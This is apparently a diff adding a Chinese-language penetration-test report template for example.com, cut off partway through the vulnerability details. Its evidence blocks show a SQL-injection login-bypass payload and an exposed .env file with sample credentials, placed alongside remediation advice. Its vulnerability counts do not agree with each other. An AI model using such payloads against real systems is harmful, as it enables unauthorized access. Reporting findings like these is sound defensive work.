@@ -1,0 +1,1388 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<title>example.com 安全评估报告</title>
+<style>
+  /* === Print Setup === */
+  @page {
+    size: A4;
+    margin: 20mm;
+    @bottom-center {
+      content: "第 " counter(page) " 页 / 共 " counter(pages) " 页";
+      font-size: 8pt;
+      color: #999;
+      font-family: "Helvetica Neue", Arial, sans-serif;
+    }
+  }
+
+  /* === Reset & Base === */
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: "PingFang SC", "Microsoft YaHei", "Helvetica Neue", Arial, sans-serif;
+    color: #2c3e50;
+    line-height: 1.7;
+    font-size: 10.5pt;
+  }
+
+  /* === Color System === */
+  :root {
+    --primary: #1a3a5c;
+    --primary-light: #2c5f8a;
+    --primary-bg: #edf2f7;
+    --critical: #dc2626;
+    --critical-bg: #fef2f2;
+    --critical-border: #b91c1c;
+    --high: #ea580c;
+    --high-bg: #fff7ed;
+    --high-border: #c2410c;
+    --medium: #ca8a04;
+    --medium-bg: #fefce8;
+    --medium-border: #a16207;
+    --low: #16a34a;
+    --low-bg: #f0fdf4;
+    --low-border: #15803d;
+    --info: #2563eb;
+    --info-bg: #eff6ff;
+    --info-border: #1d4ed8;
+    --border: #e2e8f0;
+    --text: #1e293b;
+    --text-muted: #64748b;
+    --bg-section: #f8fafc;
+  }
+
+  /* === Part Header (决策篇 / 执行篇) === */
+  .part-header {
+    page-break-before: always;
+    background: var(--primary);
+    color: #fff;
+    padding: 30px 40px;
+    margin: -20mm -20mm 30px -20mm;
+    padding-left: 60px;
+    border-left: 6px solid #fff;
+  }
+  .part-header h1 { font-size: 22pt; font-weight: 600; letter-spacing: 4px; }
+  .part-header .part-subtitle { font-size: 11pt; opacity: 0.8; margin-top: 6px; letter-spacing: 1px; }
+
+  /* === Cover Page === */
+  .cover {
+    page-break-after: always;
+    min-height: 90vh;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    text-align: center;
+  }
+  .cover-classification {
+    position: absolute;
+    top: 20mm;
+    right: 20mm;
+    border: 2px solid var(--critical);
+    color: var(--critical);
+    padding: 4px 14px;
+    font-size: 10pt;
+    font-weight: bold;
+    letter-spacing: 2px;
+    transform: rotate(0deg);
+  }
+  .cover-logo { font-size: 52px; margin-bottom: 30px; }
+  .cover-title {
+    font-size: 30pt;
+    font-weight: 700;
+    color: var(--primary);
+    letter-spacing: 6px;
+    margin-bottom: 8px;
+  }
+  .cover-subtitle {
+    font-size: 15pt;
+    color: var(--text-muted);
+    margin-bottom: 50px;
+    letter-spacing: 2px;
+  }
+  .cover-divider {
+    width: 120px;
+    border: none;
+    border-top: 3px solid var(--primary);
+    margin-bottom: 40px;
+  }
+  .cover-meta {
+    font-size: 11pt;
+    color: var(--text-muted);
+    line-height: 2.4;
+  }
+  .cover-meta strong { color: var(--text); font-weight: 600; }
+
+  /* === TOC === */
+  .toc { page-break-after: always; }
+  .toc-title {
+    font-size: 20pt;
+    color: var(--primary);
+    border-bottom: 3px solid var(--primary);
+    padding-bottom: 10px;
+    margin-bottom: 30px;
+  }
+  .toc-list { list-style: none; padding: 0; }
+  .toc-item {
+    padding: 10px 0;
+    border-bottom: 1px dotted var(--border);
+    font-size: 11.5pt;
+    display: flex;
+    justify-content: space-between;
+  }
+  .toc-item:hover { background: var(--primary-bg); }
+  .toc-item .toc-num { color: var(--primary); font-weight: 700; margin-right: 10px; }
+  .toc-item .toc-page { color: var(--text-muted); min-width: 30px; text-align: right; }
+  .toc-part { font-weight: 700; font-size: 12pt; color: var(--primary); padding: 14px 0 6px; border-bottom: none; }
+
+  /* === Sections === */
+  .section { margin-bottom: 28px; page-break-inside: avoid; }
+  .section.page-break { page-break-before: always; }
+  .section h2 {
+    color: var(--primary);
+    border-left: 5px solid var(--primary);
+    padding-left: 14px;
+    font-size: 16pt;
+    margin-bottom: 16px;
+    font-weight: 700;
+  }
+  .section h3 {
+    color: var(--primary-light);
+    font-size: 13pt;
+    margin: 18px 0 10px;
+    padding-bottom: 4px;
+    border-bottom: 1px solid var(--border);
+  }
+  .section h4 { color: var(--text); font-size: 11pt; margin: 12px 0 6px; }
+
+  /* === Tables === */
+  table { width: 100%; border-collapse: collapse; margin: 12px 0; font-size: 9.5pt; }
+  thead th {
+    background: var(--primary);
+    color: #fff;
+    padding: 9px 12px;
+    text-align: left;
+    font-weight: 500;
+    font-size: 9pt;
+    letter-spacing: 0.5px;
+  }
+  tbody td { padding: 7px 12px; border-bottom: 1px solid var(--border); vertical-align: top; }
+  tbody tr:nth-child(even) { background: #f8fafc; }
+  tbody tr:hover { background: var(--primary-bg); }
+
+  table.info-table td:first-child { width: 150px; font-weight: 600; background: var(--primary-bg); color: var(--primary); }
+
+  /* === Severity Badges === */
+  .sev-badge {
+    display: inline-block;
+    padding: 2px 10px;
+    border-radius: 3px;
+    font-size: 9pt;
+    font-weight: 700;
+    letter-spacing: 0.5px;
+  }
+  .sev-badge.critical { background: var(--critical-bg); color: var(--critical-border); border: 1px solid var(--critical-border); }
+  .sev-badge.high { background: var(--high-bg); color: var(--high-border); border: 1px solid var(--high-border); }
+  .sev-badge.medium { background: var(--medium-bg); color: var(--medium-border); border: 1px solid var(--medium-border); }
+  .sev-badge.low { background: var(--low-bg); color: var(--low-border); border: 1px solid var(--low-border); }
+  .sev-badge.info { background: var(--info-bg); color: var(--info-border); border: 1px solid var(--info-border); }
+
+  .sev-text.critical { color: var(--critical); font-weight: 700; }
+  .sev-text.high { color: var(--high); font-weight: 700; }
+  .sev-text.medium { color: var(--medium); font-weight: 700; }
+  .sev-text.low { color: var(--low); font-weight: 700; }
+  .sev-text.info { color: var(--info); font-weight: 700; }
+
+  /* === Score Display === */
+  .score-display { text-align: center; margin: 20px 0; }
+  .score-circle {
+    display: inline-block;
+    width: 100px;
+    height: 100px;
+    border-radius: 50%;
+    line-height: 100px;
+    font-size: 32pt;
+    font-weight: 800;
+    border: 5px solid;
+  }
+  .score-circle.excellent { color: var(--low); border-color: var(--low); background: var(--low-bg); }
+  .score-circle.good { color: var(--info); border-color: var(--info); background: var(--info-bg); }
+  .score-circle.warning { color: var(--medium); border-color: var(--medium); background: var(--medium-bg); }
+  .score-circle.danger { color: var(--critical); border-color: var(--critical); background: var(--critical-bg); }
+  .score-circle.poor { color: var(--high); border-color: var(--high); background: var(--high-bg); }
+
+  /* === Summary Cards === */
+  .summary-grid { display: flex; gap: 12px; margin: 16px 0; flex-wrap: wrap; }
+  .summary-card {
+    flex: 1;
+    min-width: 90px;
+    background: #fff;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 14px 10px;
+    text-align: center;
+    box-shadow: 0 1px 3px rgba(0,0,0,0.06);
+  }
+  .summary-card .val { font-size: 22pt; font-weight: 800; }
+  .summary-card .label { font-size: 8pt; color: var(--text-muted); margin-top: 2px; text-transform: uppercase; letter-spacing: 1px; }
+  .summary-card.critical .val { color: var(--critical); }
+  .summary-card.high .val { color: var(--high); }
+  .summary-card.medium .val { color: var(--medium); }
+  .summary-card.low .val { color: var(--low); }
+  .summary-card.info .val { color: var(--info); }
+  .summary-card.primary .val { color: var(--primary); }
+
+  /* === CSS-only Bar Chart === */
+  .chart-bar-container { margin: 16px 0; }
+  .chart-bar-row { display: flex; align-items: center; margin: 6px 0; }
+  .chart-bar-label { width: 80px; font-size: 9pt; color: var(--text-muted); text-align: right; padding-right: 10px; flex-shrink: 0; }
+  .chart-bar-track { flex: 1; background: #f1f5f9; border-radius: 4px; height: 24px; position: relative; overflow: hidden; }
+  .chart-bar-fill {
+    height: 100%;
+    border-radius: 4px;
+    display: flex;
+    align-items: center;
+    justify-content: flex-end;
+    padding-right: 8px;
+    font-size: 9pt;
+    font-weight: 700;
+    color: #fff;
+    min-width: 30px;
+  }
+  .chart-bar-fill.critical { background: linear-gradient(90deg, #dc2626, #ef4444); }
+  .chart-bar-fill.high { background: linear-gradient(90deg, #ea580c, #f97316); }
+  .chart-bar-fill.medium { background: linear-gradient(90deg, #ca8a04, #eab308); }
+  .chart-bar-fill.low { background: linear-gradient(90deg, #16a34a, #22c55e); }
+  .chart-bar-fill.info { background: linear-gradient(90deg, #2563eb, #3b82f6); }
+  .chart-bar-fill.primary { background: linear-gradient(90deg, var(--primary), var(--primary-light)); }
+
+  /* === CSS-only Donut Chart (simple pie using conic-gradient) === */
+  .donut-wrapper { text-align: center; margin: 16px 0; }
+  .donut-chart {
+    width: 140px;
+    height: 140px;
+    border-radius: 50%;
+    margin: 0 auto 12px;
+    position: relative;
+  }
+  .donut-hole {
+    position: absolute;
+    width: 70px;
+    height: 70px;
+    background: #fff;
+    border-radius: 50%;
+    top: 35px;
+    left: 35px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 16pt;
+    font-weight: 800;
+    color: var(--primary);
+  }
+  .donut-legend { display: flex; justify-content: center; gap: 14px; flex-wrap: wrap; font-size: 8.5pt; }
+  .donut-legend-item { display: flex; align-items: center; gap: 4px; }
+  .donut-legend-color { width: 10px; height: 10px; border-radius: 2px; }
+
+  /* === Vulnerability Card === */
+  .vuln-card {
+    margin: 14px 0;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    overflow: hidden;
+    page-break-inside: avoid;
+    box-shadow: 0 1px 3px rgba(0,0,0,0.04);
+  }
+  .vuln-card-header {
+    padding: 10px 14px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    border-bottom: 1px solid var(--border);
+  }
+  .vuln-card-header h4 { font-size: 11pt; margin: 0; }
+  .vuln-card-body { padding: 12px 14px; }
+  .vuln-card-body p { margin: 6px 0; font-size: 9.5pt; }
+  .vuln-card-body p.label { font-weight: 700; color: var(--primary); font-size: 9pt; text-transform: uppercase; letter-spacing: 0.5px; margin-top: 10px; }
+  .vuln-card.evidence-block {
+    background: #f8fafc;
+    border-left: 3px solid var(--border);
+    padding: 8px 12px;
+    margin: 8px 0;
+    font-family: "Courier New", monospace;
+    font-size: 8.5pt;
+    line-height: 1.5;
+    white-space: pre-wrap;
+    word-break: break-all;
+    max-height: 200px;
+    overflow: hidden;
+  }
+  .vuln-card.border-critical { border-left: 5px solid var(--critical); }
+  .vuln-card.border-critical .vuln-card-header { background: var(--critical-bg); }
+  .vuln-card.border-high { border-left: 5px solid var(--high); }
+  .vuln-card.border-high .vuln-card-header { background: var(--high-bg); }
+  .vuln-card.border-medium { border-left: 5px solid var(--medium); }
+  .vuln-card.border-medium .vuln-card-header { background: var(--medium-bg); }
+  .vuln-card.border-low { border-left: 5px solid var(--low); }
+  .vuln-card.border-low .vuln-card-header { background: var(--low-bg); }
+  .vuln-card.border-info { border-left: 5px solid var(--info); }
+  .vuln-card.border-info .vuln-card-header { background: var(--info-bg); }
+
+  /* === Key Findings Highlight === */
+  .key-finding {
+    display: flex;
+    gap: 12px;
+    padding: 12px 14px;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 8px 0;
+    page-break-inside: avoid;
+  }
+  .key-finding-num {
+    width: 32px;
+    height: 32px;
+    border-radius: 50%;
+    background: var(--critical);
+    color: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-weight: 800;
+    font-size: 13pt;
+    flex-shrink: 0;
+  }
+  .key-finding.high .key-finding-num { background: var(--high); }
+  .key-finding.medium .key-finding-num { background: var(--medium); }
+  .key-finding-title { font-weight: 700; font-size: 11pt; }
+  .key-finding-impact { color: var(--text-muted); font-size: 9.5pt; margin-top: 4px; }
+
+  /* === Priority Action Table === */
+  .priority-immediate { border-left: 4px solid var(--critical); background: var(--critical-bg); }
+  .priority-7day { border-left: 4px solid var(--high); background: var(--high-bg); }
+  .priority-30day { border-left: 4px solid var(--medium); background: var(--medium-bg); }
+  .priority-scheduled { border-left: 4px solid var(--info); background: var(--info-bg); }
+
+  /* === Finding Box (info/warning) === */
+  .info-box {
+    padding: 12px 16px;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 12px 0;
+    background: var(--primary-bg);
+  }
+  .info-box.warning { background: var(--medium-bg); border-color: var(--medium-border); }
+  .info-box.danger { background: var(--critical-bg); border-color: var(--critical-border); }
+
+  /* === Assessment Badge === */
+  .assessment-badge {
+    display: inline-block;
+    padding: 6px 20px;
+    border-radius: 20px;
+    font-size: 12pt;
+    font-weight: 700;
+    letter-spacing: 2px;
+  }
+  .assessment-badge.risk-high { background: var(--critical); color: #fff; }
+  .assessment-badge.risk-medium { background: var(--high); color: #fff; }
+  .assessment-badge.risk-low { background: var(--medium); color: #fff; }
+  .assessment-badge.risk-good { background: var(--low); color: #fff; }
+
+  /* === Attack Path === */
+  .attack-path {
+    margin: 16px 0;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+  .attack-path-header {
+    background: var(--critical-bg);
+    padding: 12px 16px;
+    border-bottom: 1px solid var(--critical-border);
+    font-weight: 700;
+    font-size: 12pt;
+    color: var(--critical-border);
+  }
+  .attack-path-step {
+    padding: 10px 16px;
+    border-left: 3px solid var(--high);
+    margin: 8px 16px;
+    background: var(--high-bg);
+    border-radius: 0 6px 6px 0;
+  }
+  .attack-path-step-num {
+    display: inline-block;
+    width: 22px;
+    height: 22px;
+    background: var(--high);
+    color: #fff;
+    border-radius: 50%;
+    text-align: center;
+    line-height: 22px;
+    font-size: 10pt;
+    font-weight: 700;
+    margin-right: 8px;
+  }
+  .attack-path-impact {
+    margin: 12px 16px 16px;
+    padding: 12px;
+    background: #fff;
+    border: 1px dashed var(--critical-border);
+    border-radius: 6px;
+    font-size: 9.5pt;
+  }
+
+  /* === Timeline === */
+  .timeline-table td:first-child { width: 130px; font-weight: 600; }
+
+  /* === CVSS Gauge (simple CSS) === */
+  .cvss-gauge { display: inline-flex; align-items: center; gap: 4px; }
+  .cvss-gauge-bar { width: 60px; height: 8px; background: #e2e8f0; border-radius: 4px; overflow: hidden; }
+  .cvss-gauge-fill { height: 100%; border-radius: 4px; }
+
+  /* === Footer === */
+  .footer {
+    text-align: center;
+    color: var(--text-muted);
+    font-size: 8pt;
+    margin-top: 40px;
+    padding-top: 16px;
+    border-top: 1px solid var(--border);
+  }
+
+  /* === Disclaimer box === */
+  .disclaimer {
+    background: #f8fafc;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 16px 20px;
+    margin: 16px 0;
+    font-size: 9pt;
+    color: var(--text-muted);
+    line-height: 1.8;
+  }
+
+  /* === Page break utility === */
+  .page-break { page-break-before: always; }
+
+  /* === Strategic recommendation === */
+  .strategy-box {
+    background: linear-gradient(135deg, var(--primary), var(--primary-light));
+    color: #fff;
+    padding: 20px 24px;
+    border-radius: 8px;
+    margin: 16px 0;
+  }
+  .strategy-box p { margin: 6px 0; font-size: 10pt; line-height: 1.8; }
+  .strategy-box .label { opacity: 0.8; font-size: 8pt; text-transform: uppercase; letter-spacing: 1px; }
+</style>
+</head>
+<body>
+
+<!-- ============================================================ -->
+<!-- COVER PAGE -->
+<!-- ============================================================ -->
+<div class="cover">
+  
+  <div class="cover-classification">内部机密</div>
+  
+  <div class="cover-logo">🛡️</div>
+  <div class="cover-title">example.com 安全评估报告</div>
+  <hr class="cover-divider">
+  <div class="cover-subtitle">网络安全评估报告</div>
+  <div class="cover-meta">
+    
+    <p><strong>项目名称</strong>　6月第二周安全扫描</p>
+    <p><strong>测试对象</strong>　example.com</p>
+    
+    <p><strong>测试日期</strong>　2026-06-15</p>
+    <p><strong>执行团队</strong>　KJ Security 安全团队</p>
+    <p><strong>授权范围</strong>　Web 应用层安全检查（已获授权）</p>
+    <p><strong>报告编号</strong>　RPT-2026-0615-001</p>
+  </div>
+</div>
+
+<!-- ============================================================ -->
+<!-- TABLE OF CONTENTS -->
+<!-- ============================================================ -->
+<div class="toc">
+  <h2 class="toc-title">目　录</h2>
+  <ul class="toc-list">
+    <li class="toc-part"><span>第一部分　决策篇（面向管理层）</span></li>
+    <li class="toc-item"><span><span class="toc-num">1</span>执行摘要</span><span class="toc-page">3</span></li>
+    <li class="toc-item"><span><span class="toc-num">2</span>测试概览</span><span class="toc-page">5</span></li>
+    <li class="toc-item"><span><span class="toc-num">3</span>风险评级标准</span><span class="toc-page">6</span></li>
+
+    <li class="toc-part"><span>第二部分　执行篇（面向技术人员）</span></li>
+    <li class="toc-item"><span><span class="toc-num">4</span>技术发现与漏洞详情</span><span class="toc-page">7</span></li>
+    <li class="toc-item"><span><span class="toc-num">5</span>攻击路径与后果</span><span class="toc-page">—</span></li>
+    <li class="toc-item"><span><span class="toc-num">6</span>整改时间表与路线图</span><span class="toc-page">—</span></li>
+    <li class="toc-item"><span><span class="toc-num">7</span>结论与附录</span><span class="toc-page">—</span></li>
+  </ul>
+</div>
+
+<!-- ============================================================ -->
+<!-- PART 1: 决策篇 -->
+<!-- ============================================================ -->
+<div class="part-header">
+  <h1>第一部分：决策篇</h1>
+  <div class="part-subtitle">面向管理层 · 风险态势总览与战略建议</div>
+</div>
+
+<!-- === Chapter 1: Executive Summary === -->
+<div class="section">
+  <h2>1. 执行摘要</h2>
+
+  <!-- 1.1 整体风险态势 -->
+  <h3>1.1 整体风险态势</h3>
+
+  <div class="score-display">
+    <div class="score-circle warning">58</div>
+    <p style="margin-top:8px;color:var(--text-muted);font-size:9pt;">综合安全评分（满分 100）</p>
+  </div>
+
+  <div class="summary-grid">
+    <div class="summary-card critical"><div class="val">1</div><div class="label">严重</div></div>
+    <div class="summary-card high"><div class="val">3</div><div class="label">高危</div></div>
+    <div class="summary-card medium"><div class="val">5</div><div class="label">中危</div></div>
+    <div class="summary-card low"><div class="val">2</div><div class="label">低危</div></div>
+    <div class="summary-card primary"><div class="val">18</div><div class="label">总数</div></div>
+  </div>
+
+  
+  <!-- CSS Bar Chart: 漏洞分布 -->
+  <h4 style="margin-top:20px;">漏洞严重程度分布</h4>
+  <div class="chart-bar-container">
+    
+    
+    <div class="chart-bar-row">
+      <div class="chart-bar-label">严重</div>
+      <div class="chart-bar-track">
+        <div class="chart-bar-fill critical" style="width:20.0%;">1</div>
+      </div>
+    </div>
+    
+    
+    <div class="chart-bar-row">
+      <div class="chart-bar-label">高危</div>
+      <div class="chart-bar-track">
+        <div class="chart-bar-fill high" style="width:60.0%;">3</div>
+      </div>
+    </div>
+    
+    
+    <div class="chart-bar-row">
+      <div class="chart-bar-label">中危</div>
+      <div class="chart-bar-track">
+        <div class="chart-bar-fill medium" style="width:100.0%;">5</div>
+      </div>
+    </div>
+    
+    
+    <div class="chart-bar-row">
+      <div class="chart-bar-label">低危</div>
+      <div class="chart-bar-track">
+        <div class="chart-bar-fill low" style="width:40.0%;">2</div>
+      </div>
+    </div>
+    
+  </div>
+  
+
+  <!-- 1.2 关键问题 -->
+  
+  <h3>1.2 关键问题（TOP 5）</h3>
+  
+  <div class="key-finding critical">
+    <div class="key-finding-num">1</div>
+    <div>
+      <div class="key-finding-title">SQL注入漏洞（/api/login）
+        <span class="sev-badge critical">严重</span>
+      </div>
+      <div class="key-finding-impact">💼 业务影响：攻击者可通过构造恶意SQL语句绕过认证登录管理员账户，进而获取数据库中全部用户数据和业务数据，导致核心数据泄露和系统被完全控制。</div>
+    </div>
+  </div>
+  
+  <div class="key-finding critical">
+    <div class="key-finding-num">2</div>
+    <div>
+      <div class="key-finding-title">环境配置文件（.env）暴露
+        <span class="sev-badge critical">严重</span>
+      </div>
+      <div class="key-finding-impact">💼 业务影响：.env文件包含数据库密码、Redis密码、JWT密钥等敏感信息，攻击者可直接下载并利用这些凭据访问数据库和缓存服务，造成全面数据泄露。</div>
+    </div>
+  </div>
+  
+  <div class="key-finding high">
+    <div class="key-finding-num">3</div>
+    <div>
+      <div class="key-finding-title">管理后台无访问控制
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="key-finding-impact">💼 业务影响：管理后台对外网完全开放，攻击者可对其进行暴力破解或利用已知漏洞获取管理员权限，从而控制整个应用。</div>
+    </div>
+  </div>
+  
+  <div class="key-finding high">
+    <div class="key-finding-num">4</div>
+    <div>
+      <div class="key-finding-title">HTTP未强制跳转HTTPS
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="key-finding-impact">💼 业务影响：用户通过HTTP访问时，登录凭据和会话Token以明文传输，可被网络中的中间人截获，造成账户被盗。</div>
+    </div>
+  </div>
+  
+  <div class="key-finding high">
+    <div class="key-finding-num">5</div>
+    <div>
+      <div class="key-finding-title">存储型XSS漏洞
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="key-finding-impact">💼 业务影响：攻击者可注入恶意脚本到搜索结果中，当其他用户查看搜索结果时自动执行，导致Cookie被窃取和用户操作被劫持。</div>
+    </div>
+  </div>
+  
+  
+
+  <!-- 1.3 优先级排序 -->
+  
+  <h3>1.3 优先级排序</h3>
+  <table>
+    <thead>
+      <tr><th style="width:120px;">优先级</th><th>整改措施</th><th style="width:100px;">截止期限</th></tr>
+    </thead>
+    <tbody>
+      
+      <tr class="priority-immediate">
+        <td><strong>🔴 P0 立即整改</strong></td>
+        <td>修复 /api/login SQL注入漏洞 — 使用参数化查询替代字符串拼接</td>
+        <td>24小时内</td>
+      </tr>
+      
+      <tr class="priority-immediate">
+        <td><strong>🔴 P0 立即整改</strong></td>
+        <td>阻止 .env 文件Web访问 + 重置所有已泄露的密钥和密码</td>
+        <td>24小时内</td>
+      </tr>
+      
+      <tr class="priority-immediate">
+        <td><strong>🔴 P0 立即整改</strong></td>
+        <td>为管理后台添加IP白名单限制</td>
+        <td>24小时内</td>
+      </tr>
+      
+      <tr class="priority-7day">
+        <td><strong>🟠 P1 7天内整改</strong></td>
+        <td>配置HTTP→HTTPS强制跳转</td>
+        <td>7天内</td>
+      </tr>
+      
+      <tr class="priority-7day">
+        <td><strong>🟠 P1 7天内整改</strong></td>
+        <td>修复存储型XSS漏洞 — 对所有用户输入进行HTML转义</td>
+        <td>7天内</td>
+      </tr>
+      
+    </tbody>
+  </table>
+  
+
+  <!-- 1.4 最终安全评估 -->
+  
+  <h3>1.4 最终安全评估</h3>
+  <div class="strategy-box">
+    <div class="label">整体评估</div>
+    <p>本次安全评估对 example.com 进行了全面的Web应用层安全测试，共发现 18 个安全漏洞，其中 1 个严重（CVSS 9.8）、3 个高危（CVSS 7.0-8.1）。目标系统存在可被直接利用的SQL注入漏洞和环境配置文件泄露，攻击者可据此获取数据库完整访问权限和全部敏感配置信息。整体风险等级评定为高风险，建议立即启动应急响应。</p>
+    <div class="label" style="margin-top:12px;">战略建议</div>
+    <p>本次测试暴露出该系统在安全开发实践方面存在较大差距。建议从以下三个层面系统性提升：1）开发流程层面，建立安全编码规范和代码审计机制；2）基础设施层面，完善WAF规则和访问控制策略；3）运维层面，建立定期安全扫描和漏洞响应机制。建议在完成高危漏洞修复后，安排一次全面的人工渗透测试。</p>
+  </div>
+  
+</div>
+
+<!-- === Chapter 2: 测试概览 === -->
+<div class="section page-break">
+  <h2>2. 测试概览</h2>
+
+  <h3>2.1 测试背景与目的</h3>
+  <p>本次安全评估旨在对目标系统进行全面的网络安全测试，识别潜在的安全风险和漏洞，评估系统的安全态势，并提供针对性的修复建议，以降低安全风险至可接受水平。</p>
+
+  <h3>2.2 测试范围</h3>
+  
+  <table class="info-table">
+    <tr><td>任务名称</td><td>6月第二周安全扫描</td></tr>
+    <tr><td>扫描目标</td><td>example.com</td></tr>
+    <tr><td>扫描引擎</td><td>nmap 7.94, nuclei 3.1.6</td></tr>
+    <tr><td>扫描类型</td><td>penetration</td></tr>
+    <tr><td>环境类型</td><td>PRD</td></tr>
+    <tr><td>开始时间</td><td>2026-06-15 09:00:00</td></tr>
+    <tr><td>完成时间</td><td>2026-06-15 09:45:00</td></tr>
+    <tr><td>执行人员</td><td>KJ Security 安全团队</td></tr>
+    <tr><td>授权范围</td><td>Web 应用层安全检查（已获授权）</td></tr>
+  </table>
+  
+
+  <h3>2.3 测试目标清单</h3>
+  <table>
+    <thead><tr><th>序号</th><th>目标</th><th>漏洞总数</th><th>整体风险</th></tr></thead>
+    <tbody>
+      
+      <tr>
+        <td>1</td>
+        <td>example.com</td>
+        <td>11</td>
+        <td>
+          
+          <span class="sev-badge critical">高风险</span>
+          
+        </td>
+      </tr>
+      
+    </tbody>
+  </table>
+
+  
+  <h3>2.4 限制条件</h3>
+  <div class="info-box">
+    
+    <p>['本次测试仅覆盖Web应用层安全检查，未包含内网渗透测试', '未进行社会工程学测试（钓鱼邮件、电话欺诈等）', '未包含物理安全检查（机房访问、设备物理安全等）', '未对数据库进行内部渗透测试', '扫描期间未对目标系统造成主动破坏性测试']</p>
+    
+  </div>
+  
+</div>
+
+<!-- === Chapter 3: 风险评级标准 === -->
+<div class="section page-break">
+  <h2>3. 风险评级标准</h2>
+
+  <h3>3.1 CVSS 评分体系</h3>
+  <p>本次评估采用 <strong>CVSS v3.1</strong>（通用漏洞评分系统）对漏洞进行量化评分。CVSS 分数范围为 0.0 — 10.0，分值越高代表风险越大。</p>
+
+  <h3>3.2 严重等级定义</h3>
+  <table>
+    <thead>
+      <tr><th>等级</th><th>CVSS 分数</th><th>颜色标识</th><th>定义</th><th>响应时间</th></tr>
+    </thead>
+    <tbody>
+      <tr>
+        <td><span class="sev-badge critical">严重</span></td>
+        <td>9.0 — 10.0</td>
+        <td>🔴 红色</td>
+        <td>可直接导致系统被完全控制、数据泄露或业务中断</td>
+        <td>立即（24h 内）</td>
+      </tr>
+      <tr>
+        <td><span class="sev-badge high">高危</span></td>
+        <td>7.0 — 8.9</td>
+        <td>🟠 橙色</td>
+        <td>可能导致权限提升、敏感数据泄露或重要功能受损</td>
+        <td>7 天内</td>
+      </tr>
+      <tr>
+        <td><span class="sev-badge medium">中危</span></td>
+        <td>4.0 — 6.9</td>
+        <td>🟡 黄色</td>
+        <td>在特定条件下可能被利用，影响有限</td>
+        <td>30 天内</td>
+      </tr>
+      <tr>
+        <td><span class="sev-badge low">低危</span></td>
+        <td>0.1 — 3.9</td>
+        <td>🟢 绿色</td>
+        <td>利用难度大或影响极小，但建议修复</td>
+        <td>计划内修复</td>
+      </tr>
+      <tr>
+        <td><span class="sev-badge info">信息</span></td>
+        <td>0.0</td>
+        <td>🔵 蓝色</td>
+        <td>安全信息收集，不构成直接威胁</td>
+        <td>视情况处理</td>
+      </tr>
+    </tbody>
+  </table>
+</div>
+
+<!-- ============================================================ -->
+<!-- PART 2: 执行篇 -->
+<!-- ============================================================ -->
+<div class="part-header">
+  <h1>第二部分：执行篇</h1>
+  <div class="part-subtitle">面向技术人员 · 漏洞详情、攻击分析与整改方案</div>
+</div>
+
+<!-- === Chapter 4: 技术发现与漏洞详情 === -->
+<div class="section">
+  <h2>4. 技术发现与漏洞详情</h2>
+  <p>以下按严重程度从高到低排列所有发现的安全问题。每个漏洞包含详细描述、复现步骤、证据信息、风险评估及修复建议。</p>
+
+  
+  <h3>4.1 example.com</h3>
+
+  <!-- 漏洞列表 -->
+  
+    
+    <div class="vuln-card border-critical">
+      <div class="vuln-card-header">
+        <h4>SQL注入漏洞 - /api/login</h4>
+        <span class="sev-badge critical">严重</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>登录接口的username参数未使用参数化查询，攻击者可通过构造恶意SQL语句绕过认证或获取数据库数据。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">POST /api/login
+Content-Type: application/json
+
+{"username": "admin' OR 1=1--", "password": "any"}
+
+Response: HTTP 200
+{"token": "eyJhbGciOiJIUzI1NiIs...", "role": "admin"}</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text critical">9.8</strong></p>
+        
+        
+        <p>业务影响：可能导致数据库被完全控制、全部用户数据泄露、管理员权限被窃取</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>使用参数化查询（prepared statements）替代字符串拼接。Python示例：
+conn.execute("SELECT * FROM users WHERE username=?", (username,))</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-high">
+      <div class="vuln-card-header">
+        <h4>CORS 配置过于宽松</h4>
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>服务器响应头 Access-Control-Allow-Origin 设置为 *，允许任意域名的跨域请求。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">GET /api/users
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, PUT, DELETE</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text high">7.5</strong></p>
+        
+        
+        <p>业务影响：恶意网站可读取用户敏感数据、执行未授权操作</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>将 Access-Control-Allow-Origin 限制为可信域名列表。在Nginx配置中：
+add_header Access-Control-Allow-Origin "https://trusted.example.com";</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-critical">
+      <div class="vuln-card-header">
+        <h4>环境配置文件暴露</h4>
+        <span class="sev-badge critical">严重</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>应用的 .env 文件可通过URL直接访问，文件中包含数据库连接密码、Redis密码、JWT密钥等敏感信息。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">GET /.env
+HTTP/1.1 200 OK
+Content-Type: text/plain
+
+DB_HOST=prod-db.internal
+DB_PASSWORD=P@ssw0rd2026!
+REDIS_PASSWORD=R3dis!Sec
+JWT_SECRET=super_secret_key_abc123</div>
+        
+
+        
